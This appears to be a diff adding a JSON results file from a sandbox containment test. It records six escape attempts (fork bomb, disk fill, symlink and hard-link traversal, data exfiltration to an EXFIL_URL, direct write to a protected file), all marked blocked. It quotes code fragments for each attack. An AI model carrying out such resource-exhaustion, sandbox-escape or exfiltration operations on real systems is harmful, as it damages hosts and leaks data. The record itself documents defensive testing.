@@ -1,0 +1,99 @@
+{
+  "fork_bomb": {
+    "verdict": "blocked",
+    "errors": [
+      {
+        "operation": "procs.append(subprocess.Popen([\"sleep\", \"5\"]))",
+        "type": "BlockingIOError",
+        "errno": 11,
+        "name": "EAGAIN",
+        "http_code": null,
+        "message": "[Errno 11] Resource temporarily unavailable"
+      }
+    ]
+  },
+  "disk_fill": {
+    "verdict": "blocked",
+    "errors": [
+      {
+        "operation": "f.write(os.urandom(1 << 20))",
+        "type": "OSError",
+        "errno": 28,
+        "name": "ENOSPC",
+        "http_code": null,
+        "message": "[Errno 28] No space left on device"
+      }
+    ]
+  },
+  "symlink_traversal": {
+    "verdict": "blocked",
+    "errors": [
+      {
+        "operation": "with open(link, \"a\") as f:",
+        "type": "OSError",
+        "errno": 30,
+        "name": "EROFS",
+        "http_code": null,
+        "message": "[Errno 30] Read-only file system: '/lab/workspace/evil_symlink'"
+      }
+    ],
+    "fixture_bytes": "day24-link-fixture\n",
+    "devices": [
+      122,
+      152
+    ]
+  },
+  "hard_link": {
+    "verdict": "blocked",
+    "errors": [
+      {
+        "operation": "make_link(OUTSIDE, link)",
+        "type": "OSError",
+        "errno": 18,
+        "name": "EXDEV",
+        "http_code": null,
+        "message": "[Errno 18] Invalid cross-device link: '/lab/outside-link-fixture.txt' -> '/lab/workspace/evil_hardlink'"
+      }
+    ],
+    "fixture_bytes": "day24-link-fixture\n",
+    "devices": [
+      122,
+      152
+    ]
+  },
+  "exfiltration": {
+    "verdict": "blocked",
+    "errors": [
+      {
+        "operation": "urllib.request.urlopen(EXFIL_URL, data=canary.encode(), timeout=3)",
+        "type": "URLError",
+        "errno": 111,
+        "name": "ECONNREFUSED",
+        "http_code": null,
+        "message": "<urlopen error [Errno 111] Connection refused>"
+      }
+    ]
+  },
+  "direct_write": {
+    "verdict": "blocked",
+    "errors": [
+      {
+        "operation": "return os.open(path, flags | getattr(os, \"O_NOFOLLOW\", 0) | os.O_NONBLOCK)",
+        "type": "OSError",
+        "errno": 30,
+        "name": "EROFS",
+        "http_code": null,
+        "message": "[Errno 30] Read-only file system: '/lab/d24-write-fixture.txt'"
+      },
+      {
+        "operation": "with open(path, \"r+b\", opener=open_fixture) as fixture:",
+        "type": "OSError",
+        "errno": 30,
+        "name": "EROFS",
+        "http_code": null,
+        "message": "[Errno 30] Read-only file system: '/lab/d24-write-fixture.txt'"
+      }
+    ],
+    "fixture_bytes": "day24-direct-write:0\n"
+  }
+}
